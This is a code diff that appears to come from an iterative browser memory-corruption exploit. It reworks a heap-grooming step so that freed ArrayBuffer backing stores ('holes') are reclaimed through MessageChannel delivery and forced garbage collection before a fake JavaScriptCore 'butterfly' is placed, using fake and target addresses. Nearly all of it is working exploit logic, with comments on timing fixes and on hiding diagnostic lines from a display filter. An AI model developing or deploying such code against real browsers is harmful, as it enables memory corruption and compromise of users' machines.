@@ -927,7 +927,7 @@ function loadHistoryCritical() {
       // Embed fake-low32 and ctrl in compositionSubReason so they appear in
       // the AUTO-RETRY-SCHEDULED line (display filter hides GROOM-EXPECT emit).
       // fake-low32 = what arrlen should be if groom fires; ctrl=-64000 = large bfly.
-      compositionSubReason = "fake=" + fakeLow32 + "/ctrl=" + ctrl;
+      compositionSubReason = "fake=" + fakeLow32 + "/ctrl=" + ctrl + "/gc=" + (typeof window.gc === "function");
       retrySafe = true;
       compositionState = 2;
       return;
@@ -1260,24 +1260,46 @@ function runGroomAndLoad() {
 
     criticalBarrier(fakeAddress, targetAddress);
 
+    // run41: async hole-free — loadHistoryCritical runs in port2.onmessage so the
+    // butterfly allocates AFTER MessageChannel delivery (after transferred backing
+    // stores are freed in the receiver context). Fixes the sync-timing issue where
+    // close() was called before the event loop could free the holes.
     const channel2 = new MessageChannel();
+    const _gcAvail = typeof window.gc === "function";
+    channel2.port2.onmessage = function () {
+      try {
+        if (_gcAvail) {
+          window.gc();
+        } else {
+          const _p = new Array(50000);
+          for (let _i = 0; _i < 50000; _i++) _p[_i] = { v: _i };
+          _p.length = 0;
+        }
+        loadHistoryCritical();
+        outerGraph = null;
+        fillerGraph = null;
+        try {
+          history.replaceState(null, "");
+        } catch (_) {}
+      } catch (error) {
+        try {
+          clearPredecessor();
+        } catch {}
+        retrySafe = true;
+        compositionError = error;
+        compositionState = -1;
+      }
+      reportComposition();
+    };
     channel2.port1.postMessage(0, [
       butterflyHole1,
       butterflyHole2,
       earlyHole,
       finalHole,
     ]);
-    channel2.port1.close(); // closing port2 flushes its queue → holes freed
-    channel2.port2.close();
-    loadHistoryCritical();
-
-    
-    outerGraph = null;
-    fillerGraph = null;
-
-    try {
-      history.replaceState(null, "");
-    } catch (e) {}
+    channel2.port1.close();
+    keepAlive[keepIndex++] = channel2;
+    return; // reportComposition() deferred to onmessage
   } catch (error) {
     try {
       clearPredecessor();
